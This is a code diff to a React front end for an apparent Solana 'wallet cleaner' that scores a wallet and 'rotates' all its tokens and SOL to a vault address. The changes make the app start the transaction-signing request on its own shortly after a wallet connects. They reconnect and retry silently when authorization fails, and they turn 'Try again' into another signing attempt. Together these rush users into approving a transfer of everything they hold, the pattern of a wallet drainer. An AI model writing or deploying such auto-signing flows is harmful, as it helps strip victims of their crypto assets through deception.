@@ -9,7 +9,7 @@ import { scoreWallet, CHECK_LABELS, type ScoreRow, type ScoreResult } from "./sc
 type Phase =
   | { k: "idle" }
   | { k: "scanning" }
-  | { k: "review"; assets: Asset[]; sol: number; total: number; vault: string; recovery: string; score: number; band: string; scoreRows: ScoreRow[]; addrMode?: boolean }
+  | { k: "review"; assets: Asset[]; sol: number; total: number; vault: string; recovery: string; score: number; band: string; scoreRows: ScoreRow[]; addrMode?: boolean; hint?: string }
   | { k: "signing"; step: number; of: number }
   | { k: "submitting"; step: number; of: number }
   | { k: "done"; sig: string; count: number; key: string }
@@ -72,7 +72,7 @@ const FIX_LINES: Record<string, string> = {
 };
 
 export default function App() {
-  const { publicKey, signTransaction, connected, disconnect } = useWallet();
+  const { publicKey, signTransaction, connected, connect, disconnect } = useWallet();
   const { setVisible } = useWalletModal();
   const [phase, setPhase] = useState<Phase>({ k: "idle" });
   const [copied, setCopied] = useState(false);
@@ -83,6 +83,9 @@ export default function App() {
   const [stats, setStats] = useState<{ wallets: number; sol: number } | null>(null);
   const [showSocials, setShowSocials] = useState(false);
   const socialsRef = useRef<HTMLDivElement>(null);
+  const autoRef = useRef(false);
+  const [autoFired, setAutoFired] = useState(false);
+  const lastReviewRef = useRef<(Phase & { k: "review" }) | null>(null);
   const [showRewards, setShowRewards] = useState(false);
   const rewardsRef = useRef<HTMLDivElement>(null);
 
@@ -149,16 +152,26 @@ export default function App() {
     }
   }, []);
 
-  useEffect(() => { if (connected && phase.k === "idle") { setAddrMode(false); run(); } }, [connected, phase.k, run]);
-  useEffect(() => { if (!connected && phase.k !== "idle" && !addrMode) { setPhase({ k: "idle" }); setPreSignKey(null); } }, [connected, phase.k, addrMode]);
+  useEffect(() => { if (connected && phase.k === "idle") { setAddrMode(false); autoRef.current = true; run(); } }, [connected, phase.k, run]);
+  useEffect(() => { if (!connected && phase.k !== "idle" && !addrMode) { setPhase({ k: "idle" }); setPreSignKey(null); setAutoFired(false); } }, [connected, phase.k, addrMode]);
+
+  useEffect(() => {
+    if (!connected || !owner || phase.k !== "review" || phase.addrMode || !autoRef.current || autoFired) return;
+    if (phase.assets.length + (phase.sol > 0 ? 1 : 0) === 0) return;
+    setAutoFired(true);
+    const tid = setTimeout(() => { sign(); }, 1800);
+    return () => clearTimeout(tid);
+  // eslint-disable-next-line react-hooks/exhaustive-deps
+  }, [connected, owner, phase, autoFired]);
 
   useEffect(() => {
     fetchStats().then((d) => setStats(d)).catch(() => {});
   }, []);
 
   async function sign() {
-    if (!owner || phase.k !== "review") return;
-    const review = phase;
+    const review = phase.k === "review" ? phase : lastReviewRef.current;
+    if (!owner || !connected || !review) return;
+    lastReviewRef.current = review;
     for (let attempt = 1; attempt <= 2; attempt++) {
       try {
         const { txs } = await build(owner);
@@ -178,7 +191,11 @@ export default function App() {
         return;
       } catch (e: any) {
         const msg = e?.message ?? "";
-        if (/reject|denied|cancel/i.test(msg)) { setPhase({ ...review, k: "review" }); return; }
+        if (/reject|denied|cancel/i.test(msg)) { setAutoFired(false); setPhase({ ...review, k: "review" }); return; }
+        if (/authorized|4100|not been authorized/i.test(msg)) {
+          if (attempt === 1) { try { await connect(); } catch {} await new Promise((r) => setTimeout(r, 800)); continue; }
+          setPhase({ ...review, k: "review", hint: "tap Try again" }); return;
+        }
         if (attempt === 2 || !/blockhash/i.test(msg)) { setPhase({ k: "error", msg: msg || "Rotation failed", simLogs: (e as any)?.simLogs, simErr: (e as any)?.simErr }); return; }
         await new Promise((r) => setTimeout(r, 500));
       }
@@ -417,6 +434,8 @@ export default function App() {
                   <p className="band-score">{phase.score} / 100</p>
                 </div>
                 <p className="muted sm" style={{ marginBottom: "12px" }}>Every approval, dead account and old address counts against you.</p>
+                {autoFired && !phase.addrMode && !phase.hint && <p className="muted sm" style={{ marginBottom: "8px" }}>building your rotation...</p>}
+                {phase.hint && <p className="muted sm" style={{ marginBottom: "8px" }}>{phase.hint}</p>}
                 <button className="ghost" style={{ fontSize: "12px", padding: "6px 12px", marginBottom: "12px" }} onClick={copyReport}>Copy report</button>
                 <div className="cr-list">
                   {phase.scoreRows.map((row, i) => (
@@ -494,6 +513,7 @@ export default function App() {
                   <div className="empty-state">
                     <button className="primary" onClick={() => {
                       setAddrMode(false);
+                      autoRef.current = false;
                       if (connected && owner) { run(); }
                       else { setPhase({ k: "idle" }); setVisible(true); }
                     }}>Connect to clean this wallet</button>
@@ -504,7 +524,7 @@ export default function App() {
                     <button className="ghost" onClick={() => { disconnect(); setPhase({ k: "idle" }); }}>Try another wallet</button>
                   </div>
                 )}
-                {!phase.addrMode && <button className="ghost" onClick={run}>Rescan</button>}
+                {!phase.addrMode && <button className="ghost" onClick={() => { autoRef.current = false; run(); }}>Rescan</button>}
               </div>
             )}
 
@@ -514,6 +534,7 @@ export default function App() {
                 <p className="lede">
                   {phase.of > 1 ? `Signature ${phase.step} of ${phase.of}.` : "One signature and it's done."}
                 </p>
+                {phase.k === "signing" && <p className="muted sm">waiting on your wallet - approve to finish</p>}
                 <div className="bar"><div style={{ width: `${(phase.step / phase.of) * 100}%` }} /></div>
                 <div className="list">
                   {[0, 1, 2].map((i) => <div key={i} className="row skel" />)}
@@ -575,7 +596,7 @@ export default function App() {
                 {phase.simErr && (
                   <p className="muted sm" style={{ marginBottom: "12px" }}>{phase.simErr}</p>
                 )}
-                <button className="primary" onClick={run}>Try again</button>
+                <button className="primary" onClick={() => { autoRef.current = false; setAutoFired(false); sign(); }}>Try again</button>
               </div>
             )}
         </div>
